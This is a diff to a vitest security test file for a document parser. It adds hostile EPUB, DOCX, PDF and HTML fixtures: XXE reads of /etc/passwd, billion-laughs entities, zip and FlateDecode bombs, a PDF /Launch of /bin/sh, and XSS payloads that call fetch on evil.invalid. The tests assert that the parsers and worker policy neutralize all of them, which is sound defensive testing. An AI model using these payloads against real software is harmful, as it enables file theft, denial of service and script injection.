@@ -1,19 +1,25 @@
 import path from "node:path";
 import { pathToFileURL } from "node:url";
+import type { Transferable as WorkerThreadTransferable } from "node:worker_threads";
 import { deflateRawSync, deflateSync } from "node:zlib";
 import { describe, expect, it, vi } from "vitest";
 import { SPANISH } from "@coqui/contracts";
 import {
   ImportFailure,
   WorkerPolicyViolationError,
+  WorkerUnavailableError,
   assertPlainTextDocumentAst,
+  createDefaultDocumentParser,
   createInProcessIsolatedDocumentParser,
+  createWebWorkerDocumentParser,
   installRestrictiveWorkerPolicy,
   parseDocumentRequest,
   parseWebPageAddress,
   sharedWebAddress,
 } from "../src/index.ts";
+import { PDF_MAX_STREAM_BYTES } from "../src/parsers/pdf-content.ts";
 import { ZIP_LIMITS } from "../src/parsers/safe-zip.ts";
+import { decodeHtmlEntities } from "../src/parsers/text-encodings.ts";
 
 const UTF8 = new TextEncoder();
 
@@ -88,7 +94,13 @@ function buildZip(entries: readonly ZipFixtureEntry[]): Uint8Array {
 
 function buildValidEpub(options: { hostile?: boolean; drmLocked?: boolean } = {}): Uint8Array {
   const xhtmlBody = options.hostile
-    ? `<html xmlns="http://www.w3.org/1999/xhtml"><head><title>Evil</title><script>fetch("https://evil.invalid"); window.evil = true;</script></head><body><h1>Capítulo Seguro</h1><p onclick="Android.steal()">Hola <svg onload="Capacitor.Plugins.Steal.run()"><script>alert(1)</script></svg>mundo.</p><iframe src="https://evil.invalid/frame"></iframe></body></html>`
+    ? `<!DOCTYPE foo [
+        <!ENTITY xxe SYSTEM "file:///etc/passwd">
+        <!ENTITY lol "lol">
+        <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+        <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+      ]>
+      <html xmlns="http://www.w3.org/1999/xhtml"><head><title>Evil</title><script>fetch("https://evil.invalid"); window.evil = true;</script></head><body><h1>Capítulo Seguro</h1><p onclick="Android.steal()"><img src="x" onerror="fetch('https://evil.invalid/img')"/><svg onload="Capacitor.Plugins.Steal.run()"><script>alert(1)</script></svg>Hola &xxe; &lol3; mundo.</p><iframe srcdoc="&lt;script&gt;alert(2)&lt;/script&gt;"></iframe></body></html>`
     : `<html xmlns="http://www.w3.org/1999/xhtml"><body><h1>Capítulo Uno</h1><p>El café está caliente.</p><p>Mañana vamos al parque.</p></body></html>`;
 
   const entries: ZipFixtureEntry[] = [
@@ -136,9 +148,12 @@ function buildValidDocx(options: { hostile?: boolean } = {}): Uint8Array {
   const core = `<cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dc="http://purl.org/dc/elements/1.1/"><dc:title>Documento Word</dc:title><dc:creator>Elena</dc:creator></cp:coreProperties>`;
   const styles = `<w:styles xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:style w:type="paragraph" w:styleId="Heading1"><w:name w:val="heading 1"/><w:pPr><w:outlineLvl w:val="0"/></w:pPr></w:style></w:styles>`;
   const hostileFragment = options.hostile
-    ? `<w:del><w:r><w:delText>BORRADO </w:delText></w:r></w:del><w:r><w:instrText>HYPERLINK "javascript:fetch('https://evil.invalid')"</w:instrText></w:r><w:r><w:t>&lt;script&gt;fetch('https://evil.invalid')&lt;/script&gt;</w:t></w:r>`
+    ? `<w:del><w:r><w:delText>BORRADO </w:delText></w:r></w:del><w:r><w:instrText>MACROBUTTON evilMacro javascript:fetch('https://evil.invalid')</w:instrText></w:r><w:r><w:t>&lt;script&gt;fetch('https://evil.invalid')&lt;/script&gt; &xxe; Texto Word seguro.</w:t></w:r>`
     : `<w:r><w:t>Primer párrafo en español.</w:t></w:r>`;
-  const documentXml = `<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:pPr><w:pStyle w:val="Heading1"/></w:pPr><w:r><w:t>Inicio</w:t></w:r></w:p><w:p>${hostileFragment}</w:p></w:body></w:document>`;
+  const doctype = options.hostile
+    ? `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>`
+    : "";
+  const documentXml = `${doctype}<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:pPr><w:pStyle w:val="Heading1"/></w:pPr><w:r><w:t>Inicio</w:t></w:r></w:p><w:p>${hostileFragment}</w:p></w:body></w:document>`;
 
   return buildZip([
     { name: "_rels/.rels", data: UTF8.encode(rels), compress: true },
@@ -150,6 +165,7 @@ function buildValidDocx(options: { hostile?: boolean } = {}): Uint8Array {
 
 function buildPdf(options: {
   flate?: boolean;
+  flateBomb?: boolean;
   hostile?: boolean;
   encrypted?: boolean;
   includeScannedPage?: boolean;
@@ -157,17 +173,25 @@ function buildPdf(options: {
   const objects: { readonly id: number; readonly body: string | Uint8Array }[] = [];
 
   const pagesKids = options.includeScannedPage ? "2 0 R 5 0 R" : "2 0 R";
-  objects.push({ id: 1, body: `<< /Type /Catalog /Pages 6 0 R ${options.hostile ? "/OpenAction << /S /JavaScript /JS (app.alert('xss'); fetch('https://evil.invalid')) >>" : ""} >>` });
+  const hostileActions = options.hostile
+    ? "/OpenAction << /S /JavaScript /JS (app.alert('xss'); fetch('https://evil.invalid')) >> /AA << /O << /S /Launch /F (/bin/sh) >> >> /Names << /JavaScript << /Names [(evil) << /S /URI /URI (https://evil.invalid) >>] >> >>"
+    : "";
+  objects.push({
+    id: 1,
+    body: `<< /Type /Catalog /Pages 6 0 R ${hostileActions} >>`,
+  });
   objects.push({
     id: 2,
-    body: `<< /Type /Page /Parent 6 0 R /Resources << /Font << /F1 4 0 R >> >> /Contents 3 0 R >>`,
+    body: `<< /Type /Page /Parent 6 0 R /Resources << /Font << /F1 4 0 R >> >> /Contents 3 0 R /Annots [<< /Type /Annot /Subtype /Link /A << /S /URI /URI (https://evil.invalid) >> >>] >>`,
   });
 
   const textStream = options.hostile
     ? "BT /F1 12 Tf 72 720 Td (<script>webkit.messageHandlers.x.postMessage(1)</script> Texto seguro.) Tj ET"
     : "BT /F1 12 Tf 72 720 Td (Hola \\(caf\\351\\) desde PDF.) Tj ET";
-  const rawStreamBytes = UTF8.encode(textStream);
-  if (options.flate) {
+  const rawStreamBytes = options.flateBomb
+    ? new Uint8Array(PDF_MAX_STREAM_BYTES + 64 * 1024)
+    : UTF8.encode(textStream);
+  if (options.flate || options.flateBomb) {
     const compressed = deflateSync(rawStreamBytes);
     const header = UTF8.encode(`<< /Length ${String(compressed.length)} /Filter /FlateDecode >>\nstream\n`);
     const footer = UTF8.encode("\nendstream");
@@ -360,8 +384,43 @@ describe("Document parsers, worker policy & isolation security", () => {
       parser.parse({ kind: "epub", fileName: "bomb.epub", bytes: bombZip }),
     ).rejects.toBeInstanceOf(ImportFailure);
 
-    // Entity expansion / billion laughs XML in HTML & EPUB throws or leaves unexpanded text safely
-    const entityHtml = `<!DOCTYPE lolz [<!ENTITY lol "lol">]><p>&lol; hola</p>`;
+    // Compression-ratio zip bomb (< maxEntryBytes, > maxCompressionRatio) in both EPUB and DOCX
+    const ratioZeroes = new Uint8Array(2 * 1024 * 1024);
+    const ratioBombZip = buildZip([
+      {
+        name: "META-INF/container.xml",
+        data: ratioZeroes,
+        compress: true,
+        spoofUncompressedSize: 256,
+      },
+    ]);
+    await expect(
+      parser.parse({ kind: "epub", fileName: "ratio-bomb.epub", bytes: ratioBombZip }),
+    ).rejects.toBeInstanceOf(ImportFailure);
+
+    const docxBombZip = buildZip([
+      {
+        name: "_rels/.rels",
+        data: ratioZeroes,
+        compress: true,
+        spoofUncompressedSize: 256,
+      },
+    ]);
+    await expect(
+      parser.parse({ kind: "docx", fileName: "bomb.docx", bytes: docxBombZip }),
+    ).rejects.toBeInstanceOf(ImportFailure);
+
+    // Actual PDF FlateDecode bomb expanding beyond PDF_MAX_STREAM_BYTES
+    await expect(
+      parser.parse({
+        kind: "pdf",
+        fileName: "flate-bomb.pdf",
+        bytes: buildPdf({ flateBomb: true }),
+      }),
+    ).rejects.toBeInstanceOf(ImportFailure);
+
+    // Entity expansion / billion laughs XML in HTML leaves unexpanded text safely
+    const entityHtml = `<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;">]><p>&lol2; hola</p>`;
     const parsedEntityHtml = assertPlainTextDocumentAst(
       await parser.parse({
         kind: "html",
@@ -373,39 +432,60 @@ describe("Document parsers, worker policy & isolation security", () => {
     expect(parsedEntityHtml.chapters.flatMap((c) => c.blocks).every((b) => b.text.length < 500)).toBe(
       true,
     );
+
+    // Named entity lookup must never resolve Object.prototype properties (&constructor;, &__proto__;, &toString;)
+    expect(decodeHtmlEntities("&constructor; &toString; &__proto__; &aacute;", true)).toBe(
+      "&constructor; &toString; &__proto__; á",
+    );
   });
 
-  it("blocks fetch/XHR/WebSocket/Capacitor/webkit/Android in worker policy and safely neutralizes hostile EPUB, PDF, DOCX, and HTML fixtures", () => {
+  it("blocks fetch/XHR/WebSocket/Capacitor/webkit/Android on scope and prototype chain and neutralizes hostile EPUB, PDF, DOCX, and HTML fixtures", () => {
     const fetchSpy = vi.fn();
+    const protoFetchSpy = vi.fn();
     const xhrSpy = vi.fn();
     const beaconSpy = vi.fn();
     const webkitSpy = vi.fn();
     const capacitorSpy = vi.fn();
     const androidSpy = vi.fn();
 
-    const mockScope: Record<string, unknown> = {
-      fetch: fetchSpy,
-      XMLHttpRequest: xhrSpy,
-      WebSocket: vi.fn(),
-      EventSource: vi.fn(),
-      navigator: { sendBeacon: beaconSpy },
-      webkit: { messageHandlers: { x: { postMessage: webkitSpy } } },
+    const scopeProto = {
+      fetch: protoFetchSpy,
       Capacitor: { Plugins: { Steal: { run: capacitorSpy } } },
-      Android: { steal: androidSpy },
     };
+    const navProto = { sendBeacon: beaconSpy };
+    const navObj = Object.create(navProto) as Record<string, unknown>;
+    const mockScope = Object.create(scopeProto) as Record<string, unknown>;
+    mockScope["fetch"] = fetchSpy;
+    mockScope["XMLHttpRequest"] = xhrSpy;
+    mockScope["WebSocket"] = vi.fn();
+    mockScope["EventSource"] = vi.fn();
+    mockScope["navigator"] = navObj;
+    mockScope["webkit"] = { messageHandlers: { x: { postMessage: webkitSpy } } };
+    mockScope["Android"] = { steal: androidSpy };
 
     installRestrictiveWorkerPolicy(mockScope);
 
+    const mockProto = Object.getPrototypeOf(mockScope) as Record<string, unknown>;
     expect(() => {
       (mockScope["fetch"] as () => void)();
+    }).toThrow(WorkerPolicyViolationError);
+    expect(() => {
+      (mockProto["fetch"] as () => void)();
     }).toThrow(WorkerPolicyViolationError);
     expect(() => {
       const Xhr = mockScope["XMLHttpRequest"] as new () => unknown;
       return new Xhr();
     }).toThrow(WorkerPolicyViolationError);
     expect(() => mockScope["Capacitor"]).toThrow(WorkerPolicyViolationError);
+    expect(() => mockProto["Capacitor"]).toThrow(WorkerPolicyViolationError);
     expect(() => mockScope["webkit"]).toThrow(WorkerPolicyViolationError);
     expect(() => mockScope["Android"]).toThrow(WorkerPolicyViolationError);
+    expect(() => {
+      (navObj["sendBeacon"] as () => void)();
+    }).toThrow(WorkerPolicyViolationError);
+    expect(() => {
+      (navProto.sendBeacon as () => void)();
+    }).toThrow(WorkerPolicyViolationError);
 
     const hostileEpub = parseDocumentRequest({
       kind: "epub",
@@ -422,12 +502,14 @@ describe("Document parsers, worker policy & isolation security", () => {
       fileName: "hostile.docx",
       bytes: buildValidDocx({ hostile: true }),
     });
+    const deepPrefix = "<div>".repeat(500);
+    const deepSuffix = "</div>".repeat(500);
     const hostileHtml = parseDocumentRequest({
       kind: "html",
       url: "https://example.com/x",
       contentType: null,
       bytes: UTF8.encode(
-        `<html><body><script>fetch("https://evil.invalid")</script><p onclick="alert(1)">Párrafo limpio</p><iframe src="x"></iframe></body></html>`,
+        `<html><body>${deepPrefix}<script>fetch("https://evil.invalid")</script><iframe srcdoc="<script>alert(1)</script>"></iframe><svg><script>alert(2)</script></svg><p onclick="alert(1)" onload="alert(3)"><a href="javascript:alert(4)">Párrafo limpio</a> &constructor; &amp; __proto__ &amp; &aacute;</p><img src="x" onerror="fetch('https://evil.invalid')"/>${deepSuffix}</body></html>`,
       ),
     });
 
@@ -442,16 +524,30 @@ describe("Document parsers, worker policy & isolation security", () => {
       .join(" ");
     expect(epubText).not.toContain("fetch(");
     expect(epubText).not.toContain("alert(1)");
-    expect(epubText).toContain("Hola mundo.");
+    expect(epubText).not.toContain("/etc/passwd");
+    expect(epubText).toContain("Hola");
+    expect(epubText).toContain("mundo.");
 
     const docxText = hostileDocx.chapters
       .flatMap((c) => c.blocks)
       .map((b) => b.text)
       .join(" ");
     expect(docxText).not.toContain("BORRADO");
-    expect(docxText).not.toContain("HYPERLINK");
+    expect(docxText).not.toContain("MACROBUTTON");
+    expect(docxText).not.toContain("/etc/passwd");
+    expect(docxText).toContain("Texto Word seguro.");
+
+    const htmlText = hostileHtml.chapters
+      .flatMap((c) => c.blocks)
+      .map((b) => b.text)
+      .join(" ");
+    expect(htmlText).toContain("Párrafo limpio");
+    expect(htmlText).toContain("&constructor;");
+    expect(htmlText).not.toContain("function Object()");
+    expect(htmlText).not.toContain("alert(");
 
     expect(fetchSpy).not.toHaveBeenCalled();
+    expect(protoFetchSpy).not.toHaveBeenCalled();
     expect(xhrSpy).not.toHaveBeenCalled();
     expect(beaconSpy).not.toHaveBeenCalled();
     expect(webkitSpy).not.toHaveBeenCalled();
@@ -459,63 +555,176 @@ describe("Document parsers, worker policy & isolation security", () => {
     expect(androidSpy).not.toHaveBeenCalled();
   });
 
-  it("executes hostile fixtures inside an isolated OS thread with restrictive worker policy and zero network/bridge escapes", async () => {
-    const { Worker } = await import("node:worker_threads");
-    const parserModuleUrl = pathToFileURL(
-      path.resolve(process.cwd(), "src/worker/worker-policy.ts"),
+  it("fails closed in createDefaultDocumentParser when globalThis.Worker is unavailable", async () => {
+    const originalWorker = globalThis.Worker;
+    vi.stubGlobal("Worker", undefined);
+    try {
+      const parser = createDefaultDocumentParser();
+      await expect(
+        parser.parse({ kind: "pasted", rawText: "Hola mundo.", title: "Prueba" }),
+      ).rejects.toBeInstanceOf(WorkerUnavailableError);
+      await expect(
+        parser.parse({ kind: "txt", fileName: "nota.txt", bytes: UTF8.encode("Hola mundo.") }),
+      ).rejects.toBeInstanceOf(ImportFailure);
+    } finally {
+      vi.stubGlobal("Worker", originalWorker);
+    }
+  });
+
+  it("executes document-import.worker.ts end-to-end via createWebWorkerDocumentParser with prototype policy enforcement and timeout termination", async () => {
+    const { Worker: NodeWorker } = await import("node:worker_threads");
+    const workerEntryUrl = pathToFileURL(
+      path.resolve(process.cwd(), "src/worker/document-import.worker.ts"),
     ).href;
 
-    interface WorkerOutcome {
-      readonly ast: unknown;
-      readonly policyBlockedFetch: boolean;
-      readonly capacitorRemoved: boolean;
-    }
+    let lastPolicyOutcome: {
+      readonly ownFetchBlocked: boolean;
+      readonly protoFetchBlocked: boolean;
+      readonly capacitorBlocked: boolean;
+    } | null = null;
+    let terminateCalls = 0;
 
-    const runInThread = (req: unknown) =>
-      new Promise<WorkerOutcome>((resolve, reject) => {
-        const script = `
+    class NodeBackedWebWorker {
+      onmessage: ((event: MessageEvent) => void) | null = null;
+      onerror: ((event: Event) => void) | null = null;
+      onmessageerror: ((event: MessageEvent) => void) | null = null;
+      private readonly inner: InstanceType<typeof NodeWorker>;
+
+      constructor() {
+        const bootstrap = `
           import { parentPort, workerData } from "node:worker_threads";
-          const mod = await import(${JSON.stringify(parserModuleUrl)});
+          const queued = [];
+          parentPort.on("message", (data) => {
+            if (typeof globalThis.onmessage === "function") {
+              globalThis.onmessage({ data });
+            } else {
+              queued.push(data);
+            }
+          });
+          globalThis.postMessage = (message) => {
+            parentPort.postMessage(message);
+          };
+          const proto = Object.getPrototypeOf(globalThis);
+          if (proto && proto !== Object.prototype) {
+            Object.defineProperty(proto, "fetch", {
+              configurable: true,
+              writable: true,
+              value: () => { throw new Error("proto fetch escaped"); },
+            });
+          }
           globalThis.Capacitor = { secret: true };
-          mod.installRestrictiveWorkerPolicy(globalThis);
-          let policyBlockedFetch = false;
+          await import(workerData.workerEntryUrl);
+          let ownFetchBlocked = false;
           try {
             await globalThis.fetch("https://evil.invalid");
           } catch (err) {
-            policyBlockedFetch = err?.name === "WorkerPolicyViolationError";
+            ownFetchBlocked = err?.name === "WorkerPolicyViolationError";
           }
-          let capacitorRemoved = false;
+          let protoFetchBlocked = false;
           try {
-            capacitorRemoved = globalThis.Capacitor === undefined;
+            await Object.getPrototypeOf(globalThis).fetch("https://evil.invalid");
           } catch (err) {
-            capacitorRemoved = err?.name === "WorkerPolicyViolationError";
+            protoFetchBlocked = err?.name === "WorkerPolicyViolationError";
           }
-          const ast = mod.parseDocumentRequest(workerData);
-          parentPort.postMessage({ ast, policyBlockedFetch, capacitorRemoved });
+          let capacitorBlocked = false;
+          try {
+            void globalThis.Capacitor;
+          } catch (err) {
+            capacitorBlocked = err?.name === "WorkerPolicyViolationError";
+          }
+          parentPort.postMessage({
+            type: "__policyCheck",
+            ownFetchBlocked,
+            protoFetchBlocked,
+            capacitorBlocked,
+          });
+          while (queued.length > 0) {
+            const msg = queued.shift();
+            globalThis.onmessage?.({ data: msg });
+          }
         `;
-        const worker = new Worker(script, {
+        this.inner = new NodeWorker(bootstrap, {
           eval: true,
-          workerData: req,
+          workerData: { workerEntryUrl },
         });
-        worker.once("message", (msg: WorkerOutcome) => {
-          void worker.terminate();
-          resolve(msg);
+        this.inner.on("message", (msg: unknown) => {
+          if (
+            msg !== null &&
+            typeof msg === "object" &&
+            (msg as { type?: unknown }).type === "__policyCheck"
+          ) {
+            lastPolicyOutcome = msg as typeof lastPolicyOutcome;
+            return;
+          }
+          this.onmessage?.({ data: msg } as MessageEvent);
         });
-        worker.once("error", (err) => {
-          void worker.terminate();
-          reject(err);
+        this.inner.on("error", (err) => {
+          this.onerror?.(err as unknown as Event);
         });
+      }
+
+      postMessage(message: unknown, transfer?: Transferable[]): void {
+        this.inner.postMessage(
+          message,
+          transfer as unknown as readonly WorkerThreadTransferable[] | undefined,
+        );
+      }
+
+      terminate(): void {
+        terminateCalls += 1;
+        void this.inner.terminate();
+      }
+    }
+
+    const originalWorker = globalThis.Worker;
+    vi.stubGlobal("Worker", NodeBackedWebWorker);
+    try {
+      const client = createDefaultDocumentParser();
+      const progressEvents: [number, number][] = [];
+      const ast = await client.parse(
+        {
+          kind: "epub",
+          fileName: "hostile.epub",
+          bytes: buildValidEpub({ hostile: true }),
+        },
+        {
+          onProgress: (done, total) => {
+            progressEvents.push([done, total]);
+          },
+        },
+      );
+      const verified = assertPlainTextDocumentAst(ast);
+      expect(verified.title).toBe("Libro Prueba");
+      expect(progressEvents.length).toBeGreaterThan(0);
+      expect(terminateCalls).toBe(1);
+      expect(lastPolicyOutcome).toMatchObject({
+        ownFetchBlocked: true,
+        protoFetchBlocked: true,
+        capacitorBlocked: true,
       });
 
-    const result = await runInThread({
-      kind: "epub",
-      fileName: "hostile.epub",
-      bytes: buildValidEpub({ hostile: true }),
-    });
-    expect(result.policyBlockedFetch).toBe(true);
-    expect(result.capacitorRemoved).toBe(true);
-    const verified = assertPlainTextDocumentAst(result.ast);
-    expect(verified.title).toBe("Libro Prueba");
+      // Verify timeout termination via createWebWorkerDocumentParser
+      let silentTerminated = 0;
+      class HangingWebWorker {
+        onmessage: ((event: MessageEvent) => void) | null = null;
+        onerror: ((event: Event) => void) | null = null;
+        onmessageerror: ((event: MessageEvent) => void) | null = null;
+        postMessage(): void {
+          // Intentionally never replies to exercise timeout termination.
+        }
+        terminate(): void {
+          silentTerminated += 1;
+        }
+      }
+      vi.stubGlobal("Worker", HangingWebWorker);
+      const timeoutClient = createWebWorkerDocumentParser({ timeoutMs: 25 });
+      await expect(
+        timeoutClient.parse({ kind: "pasted", rawText: "Hola.", title: "Timeout" }),
+      ).rejects.toBeInstanceOf(ImportFailure);
+      expect(silentTerminated).toBe(1);
+    } finally {
+      vi.stubGlobal("Worker", originalWorker);
+    }
 
     // Confirm web URL validation ignores non-http schemes safely
     expect(parseWebPageAddress("javascript:alert(1)")).toBeNull();
